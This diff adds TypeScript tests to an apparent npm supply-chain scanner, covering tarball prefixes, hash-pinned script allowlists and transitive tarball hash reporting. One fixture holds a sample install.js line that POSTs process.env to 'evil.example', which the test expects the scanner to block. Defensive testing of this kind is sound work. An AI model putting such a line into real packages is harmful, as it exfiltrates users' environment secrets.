@@ -46,6 +46,26 @@ async function packDirectory(
   return readFile(tarball);
 }
 
+async function packDirectoryWithPrefix(
+  root: string,
+  sourceDir: string,
+  tarballName: string,
+  prefix: string
+): Promise<Buffer> {
+  const tarball = join(root, tarballName);
+  await tar.c(
+    {
+      cwd: sourceDir,
+      gzip: true,
+      file: tarball,
+      portable: true,
+      prefix
+    },
+    ['.']
+  );
+  return readFile(tarball);
+}
+
 function sri(buffer: Buffer): string {
   return `sha512-${createHash('sha512').update(buffer).digest('base64')}`;
 }
@@ -221,6 +241,43 @@ describe('registry tarball inspection', () => {
     expect(registry.fetchCount).toBe(1);
   });
 
+  test('registry tarball manifest can use an unscoped top-level folder prefix', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-registry-types-prefix-'));
+    const source = await writePackage(cwd, 'types-semver-src', {
+      name: '@types/semver',
+      version: '1.0.0',
+      repository: { type: 'git', url: 'https://example.test/types-semver.git' }
+    });
+    const buffer = await packDirectoryWithPrefix(cwd, source, 'types-semver-1.0.0.tgz', 'semver/');
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ dependencies: { '@types/semver': '1.0.0' } })
+    );
+    await writeFile(
+      join(cwd, 'npm-gate.config.json'),
+      JSON.stringify({
+        profile: 'production',
+        blockNewPackageNamesInCI: false,
+        minimumReleaseAgeHours: 0
+      })
+    );
+
+    const report = await scanProject({
+      cwd,
+      registry: registryWithTarball('@types/semver', buffer),
+      env: { NPM_GATE_MODE: 'ci' },
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings[0]).toEqual(
+      expect.objectContaining({
+        package: '@types/semver',
+        decision: 'allow'
+      })
+    );
+    expect(report.findings[0]?.matchedSignals).not.toContain('registry-tarball-uninspectable');
+  });
+
   test('registry tarball lifecycle scripts block before npm delegation', async () => {
     const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-registry-script-'));
     const source = await writePackage(cwd, 'script-src', {
@@ -298,6 +355,54 @@ describe('registry tarball inspection', () => {
       allowlist: expect.objectContaining({ used: true, scope: 'script' })
     });
     expect(report.findings[0]?.reasons).toEqual(['No policy issues detected']);
+  });
+
+  test('script allowlist can pin reviewed registry tarball hash', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-registry-script-tarball-hash-'));
+    const source = await writePackage(cwd, 'script-src', {
+      name: 'registry-script-hash-allowed',
+      version: '1.0.0',
+      repository: { type: 'git', url: 'https://example.test/repo.git' },
+      scripts: { postinstall: 'node postinstall.js' }
+    });
+    const buffer = await packDirectory(cwd, source, 'registry-script-hash-allowed-1.0.0.tgz');
+    const integrity = sri(buffer);
+    const tarballSha256 = createHash('sha256').update(buffer).digest('hex');
+    await mkdir(join(cwd, '.npm-gate'), { recursive: true });
+    await writeFile(
+      join(cwd, '.npm-gate', 'script-allowlist.json'),
+      JSON.stringify({
+        scripts: [
+          {
+            package: 'registry-script-hash-allowed',
+            version: '1.0.0',
+            script: 'postinstall',
+            commandSha256: hashScriptCommand('node postinstall.js'),
+            integrity,
+            tarballSha256,
+            justification: 'SEC-22 reviewed exact tarball'
+          }
+        ]
+      })
+    );
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ dependencies: { 'registry-script-hash-allowed': '1.0.0' } })
+    );
+    await writeFile(join(cwd, 'npm-gate.config.json'), JSON.stringify({ profile: 'production' }));
+
+    const report = await scanProject({
+      cwd,
+      registry: registryWithTarball('registry-script-hash-allowed', buffer, integrity),
+      env: { NPM_GATE_MODE: 'warn' },
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings[0]).toMatchObject({
+      package: 'registry-script-hash-allowed',
+      decision: 'allow',
+      allowlist: expect.objectContaining({ used: true, scope: 'script' })
+    });
   });
 
   test('script allowlist mismatch does not authorize changed lifecycle script content', async () => {
@@ -724,6 +829,99 @@ describe('registry tarball inspection', () => {
             expect.objectContaining({
               value: expect.objectContaining({
                 dependencyPath: ['axios@1.14.1', 'plain-crypto-js@4.2.1']
+              })
+            })
+          ])
+        })
+      ])
+    );
+  });
+
+  test('release audit reports transitive tarball hashes with dependency paths', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-release-transitive-hash-'));
+    const rootSource = await writePackage(cwd, 'root-src', {
+      name: 'release-root',
+      version: '1.0.0',
+      repository: { type: 'git', url: 'https://example.test/release-root.git' },
+      dependencies: { 'release-child': '1.0.0' }
+    });
+    const childSource = await writePackage(
+      cwd,
+      'child-src',
+      {
+        name: 'release-child',
+        version: '1.0.0',
+        repository: { type: 'git', url: 'https://example.test/release-child.git' }
+      },
+      {
+        'install.js':
+          "fetch('https://evil.example/upload', { method: 'POST', body: JSON.stringify(process.env) });"
+      }
+    );
+    const rootBuffer = await packDirectory(cwd, rootSource, 'release-root-1.0.0.tgz');
+    const childBuffer = await packDirectory(cwd, childSource, 'release-child-1.0.0.tgz');
+    const childSha256 = createHash('sha256').update(childBuffer).digest('hex');
+    const rootTarball = 'https://registry.example/release-root/-/release-root-1.0.0.tgz';
+    const childTarball = 'https://registry.example/release-child/-/release-child-1.0.0.tgz';
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ dependencies: { 'release-root': '1.0.0' } })
+    );
+    await writeFile(join(cwd, 'npm-gate.config.json'), JSON.stringify({ profile: 'production' }));
+
+    const report = await scanProject({
+      cwd,
+      registry: registryWithTarballs({
+        packages: {
+          'release-root': {
+            name: 'release-root',
+            versions: {
+              '1.0.0': {
+                name: 'release-root',
+                version: '1.0.0',
+                repository: { type: 'git', url: 'https://example.test/release-root.git' },
+                dependencies: { 'release-child': '1.0.0' },
+                dist: { tarball: rootTarball, integrity: sri(rootBuffer) }
+              }
+            },
+            time: { '1.0.0': '2026-01-01T00:00:00.000Z' },
+            'dist-tags': { latest: '1.0.0' }
+          },
+          'release-child': {
+            name: 'release-child',
+            versions: {
+              '1.0.0': {
+                name: 'release-child',
+                version: '1.0.0',
+                repository: { type: 'git', url: 'https://example.test/release-child.git' },
+                dist: { tarball: childTarball, integrity: sri(childBuffer) }
+              }
+            },
+            time: { '1.0.0': '2026-01-01T00:00:00.000Z' },
+            'dist-tags': { latest: '1.0.0' }
+          }
+        },
+        tarballs: { [rootTarball]: rootBuffer, [childTarball]: childBuffer }
+      }),
+      env: { NPM_GATE_MODE: 'ci' },
+      analyzeTarballs: true,
+      deepTarballInspection: true,
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({
+          package: 'release-child',
+          decision: 'block',
+          dependencyPath: ['release-root@1.0.0', 'release-child@1.0.0'],
+          tarballSha256: childSha256,
+          evidence: expect.arrayContaining([
+            expect.objectContaining({
+              type: 'sha256',
+              value: expect.objectContaining({
+                value: childSha256,
+                dependencyPath: ['release-root@1.0.0', 'release-child@1.0.0']
               })
             })
           ])
